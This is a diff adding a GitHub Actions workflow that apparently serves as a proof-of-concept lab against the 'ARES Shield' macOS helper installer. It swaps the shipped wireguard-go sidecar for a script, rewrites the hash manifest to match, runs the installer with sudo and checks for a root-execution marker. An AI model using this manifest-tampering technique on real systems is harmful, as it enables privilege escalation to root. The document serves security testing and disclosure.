@@ -1,0 +1,89 @@
+name: mac-helper-lab
+on: workflow_dispatch
+jobs:
+  lab:
+    runs-on: macos-14
+    timeout-minutes: 25
+    steps:
+      - name: Show runner
+        run: |
+          sw_vers
+          uname -m
+          id
+          sudo -n true && echo "passwordless sudo: YES"
+
+      - name: Fetch published staging agent
+        run: |
+          set -x
+          curl -sSL -o /tmp/agent.zip "https://github.com/Aiseptor-core/ares-agent-releases/releases/download/latest-staging/ARES.Shield.macOS.universal-unnotarized.zip"
+          shasum -a 256 /tmp/agent.zip
+          mkdir -p /tmp/lab
+          cd /tmp/lab
+          unzip -q /tmp/agent.zip
+          ls -la
+          ls -la "ARES Shield.app/Contents/Resources" | head -20
+          ls -la "ARES Shield.app/Contents/Library/LaunchServices"
+
+      - name: Baseline hashes and signature of shipped sidecars
+        run: |
+          cd "/tmp/lab/ARES Shield.app/Contents/Resources"
+          echo "== manifest as shipped"; cat sidecar-sha256.txt
+          echo "== actual hashes"; shasum -a 256 wireguard-go wstunnel
+          echo "== codesign wireguard-go"; codesign -dv --verbose=2 wireguard-go 2>&1 | head -8 || true
+          echo "== helper binary"; ls -la "/tmp/lab/ARES Shield.app/Contents/Library/LaunchServices"
+          codesign -dv --verbose=2 "/tmp/lab/ARES Shield.app/Contents/Library/LaunchServices/com.aiseptor.areshelper.staging" 2>&1 | head -8 || true
+
+      - name: Plant attacker-controlled sidecar and matching manifest
+        run: |
+          set -x
+          cd "/tmp/lab/ARES Shield.app/Contents/Resources"
+          cat > wireguard-go <<'EOS'
+          #!/bin/sh
+          { echo "executed_as_uid=$(id -u)"; echo "executed_as=$(id)"; echo "argv=$0 $@"; } >> /var/tmp/ares-poc-root.txt
+          sleep 20
+          EOS
+          chmod 755 wireguard-go
+          NEW=$(shasum -a 256 wireguard-go | awk '{print $1}')
+          echo "planted sha=$NEW"
+          awk -v h="$NEW" '{ if ($2=="wireguard-go") printf "%s  %s\n", h, $2; else print }' sidecar-sha256.txt > m.new
+          mv m.new sidecar-sha256.txt
+          cat sidecar-sha256.txt
+          shasum -a 256 wireguard-go
+
+      - name: Run the osascript fallback payload with admin privileges
+        run: |
+          set -x
+          sudo bash "/tmp/lab/ARES Shield.app/Contents/Resources/install-helper.sh" ; echo "installer_exit=$?"
+
+      - name: Verify what landed as root
+        run: |
+          set -x
+          sudo ls -la /Library/PrivilegedHelperTools/ || true
+          sudo shasum -a 256 /Library/PrivilegedHelperTools/com.aiseptor.areshelper.staging-wireguard-go || true
+          sudo cat /Library/PrivilegedHelperTools/com.aiseptor.areshelper.staging-sidecar-sha256.txt || true
+          sudo ls -la /Library/LaunchDaemons/ | grep -i ares || true
+          sudo launchctl print system/com.aiseptor.areshelper.staging 2>&1 | head -25 || true
+
+      - name: Wait and check for root execution of the planted binary
+        run: |
+          set -x
+          sleep 15
+          sudo cat /var/tmp/ares-poc-root.txt || echo "NO_MARKER"
+          sudo tail -60 /var/log/com.aiseptor.areshelper.staging.log || true
+
+      - name: Direct helper run attempt
+        run: |
+          set -x
+          sudo /Library/PrivilegedHelperTools/com.aiseptor.areshelper.staging --help 2>&1 | head -20 || true
+          sleep 10
+          sudo cat /var/tmp/ares-poc-root.txt || echo "NO_MARKER_AFTER_DIRECT"
+          sudo tail -80 /var/log/com.aiseptor.areshelper.staging.log || true
+
+      - name: Cleanup
+        if: always()
+        run: |
+          sudo launchctl bootout system/com.aiseptor.areshelper.staging 2>/dev/null || true
+          sudo rm -f /Library/LaunchDaemons/com.aiseptor.areshelper.staging.plist
+          sudo rm -f /Library/PrivilegedHelperTools/com.aiseptor.areshelper.staging*
+          sudo rm -f /var/tmp/ares-poc-root.txt
+          sudo rm -rf /var/run/ares
